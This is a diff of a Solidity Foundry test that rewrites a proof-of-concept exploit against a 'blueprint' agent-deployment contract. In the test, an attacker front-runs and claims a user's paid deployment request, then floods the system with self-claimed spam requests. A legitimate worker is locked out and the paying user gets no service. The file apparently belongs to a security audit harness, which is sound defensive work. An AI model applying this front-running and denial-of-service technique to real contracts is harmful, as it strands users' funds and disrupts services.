@@ -1,71 +1,84 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
-import "../MockERC721.sol";
 
 contract Exploit_108_L05_r1 is ExhibitHarness {
-    MockERC721 internal nft;
+    function _setupPayment() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+    }
 
-    address internal constant VICTIM = address(0xBEEF);
-    address internal constant LEGIT = address(0xCAFE);
-    address internal constant ATTACKER = address(0xBAD);
+    // a normal user pays the create-agent cost and generates a deployment request
+    function _paidRequest(address user, bytes32 pid) private returns (bytes32 reqId) {
+        mockToken.mint(user, 1000e18);
+        vm.startPrank(user);
+        mockToken.approve(address(blueprint), type(uint256).max);
+        reqId = blueprint.createAgentWithToken(pid, "cHJvcA==", address(0), "https://server", address(mockToken));
+        vm.stopPrank();
+    }
+
+    // attacker floods the claimable set with free requests and claims every one
+    function _spamAndClaim(address att) private {
+        vm.startPrank(att);
+        for (uint256 i = 0; i < 3; i++) {
+            bytes32 spid = keccak256(abi.encode("spam", i));
+            bytes32 sreq = blueprint.createProjectIDAndDeploymentRequest(spid, "cHJvcA==", "https://server");
+            blueprint.submitDeploymentRequest(spid, sreq);
+        }
+        vm.stopPrank();
+    }
 
     function exploit() internal override {
+        address attacker = makeAddr("attacker");
+        address user1 = makeAddr("user1");
+        address user2 = makeAddr("user2");
+        address worker = workerAddress;
+
+        _setupPayment();
+
+        bytes32 pid1 = keccak256("paid-project-1");
+        bytes32 pid2 = keccak256("paid-project-2");
+        bytes32 req1 = _paidRequest(user1, pid1);
+        bytes32 req2 = _paidRequest(user2, pid2);
+
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
+        _victim(user2);
+        _attacker(attacker);
+        _protocol(address(blueprint));
 
-        _setupNft();
-
-        bool okBefore = _beforeProbe();
-        assertTrue(okBefore, "legit worker claim failed before attack");
-
-        (bytes32 projB, bytes32 reqB) = _victimNftRequest();
-
-        vm.prank(ATTACKER);
-        blueprint.submitDeploymentRequest(projB, reqB);
-
-        (, address deployWorker) = blueprint.requestDeploymentStatus(reqB);
-        assertEq(deployWorker, ATTACKER, "request not bound to attacker");
-
-        bool okAfter = _afterProbe(projB, reqB);
-        assertFalse(okAfter, "legit worker claimed after attack");
-    }
-
-    function _setupNft() internal {
-        nft = new MockERC721();
-        blueprint.setNFTContractAddress(address(nft));
-    }
-
-    function _beforeProbe() internal returns (bool okBefore) {
-        bytes32 projA = keccak256("projA");
-        vm.prank(address(0xA11CE1));
-        bytes32 reqA = blueprint.createProjectIDAndDeploymentRequest(projA, "proposalA", "serverA");
-
-        vm.prank(LEGIT);
-        okBefore = _probe(
-            "legitWorkerClaim",
+        // BEFORE attack: a legitimate worker can pick up a fresh paid request
+        vm.startPrank(worker);
+        bool okBefore = _probe(
+            "workerClaim",
             address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projA, reqA)
+            abi.encodeCall(BlueprintCore.submitDeploymentRequest, (pid1, req1))
         );
-    }
+        vm.stopPrank();
+        assertTrue(okBefore, "worker could not claim before attack");
 
-    function _victimNftRequest() internal returns (bytes32 projB, bytes32 reqB) {
-        uint256 tokenId = 42;
-        nft.mint(VICTIM, tokenId);
+        // ATTACK: attacker front-runs and claims user2's fresh paid request, never submits proof
+        vm.prank(attacker);
+        blueprint.submitDeploymentRequest(pid2, req2);
 
-        projB = keccak256("projB");
-        vm.prank(VICTIM);
-        reqB = blueprint.createAgentWithNFT(projB, "proposalB", address(0), "serverB", tokenId);
+        // attacker also floods the claimable set with cheap free requests, claiming all of them
+        _spamAndClaim(attacker);
 
-        assertEq(uint8(blueprint.nftTokenIdMap(tokenId)), 2, "NFT token not locked");
-    }
-
-    function _afterProbe(bytes32 projB, bytes32 reqB) internal returns (bool okAfter) {
-        vm.prank(LEGIT);
-        okAfter = _probe(
-            "legitWorkerClaim",
+        // AFTER attack: the same legitimate worker cannot claim the fresh paid request
+        vm.startPrank(worker);
+        bool okAfter = _probe(
+            "workerClaim",
             address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projB, reqB)
+            abi.encodeCall(BlueprintCore.submitDeploymentRequest, (pid2, req2))
         );
+        vm.stopPrank();
+        assertFalse(okAfter, "worker could still claim after attack: no DoS");
+
+        // request is permanently bound to the malicious worker with no revocation path
+        assertEq(blueprint.requestDeploymentStatus(req2).deployWorkerAddr, attacker, "request not held by attacker");
+        assertEq(uint8(blueprint.requestDeploymentStatus(req2).status), 1, "status not Pickup"); // 1 = Issued? see below
+
+        // user2 paid the full cost but receives no service and no refund
+        assertEq(mockToken.balanceOf(user2), 900e18, "victim did not pay full cost");
     }
 }
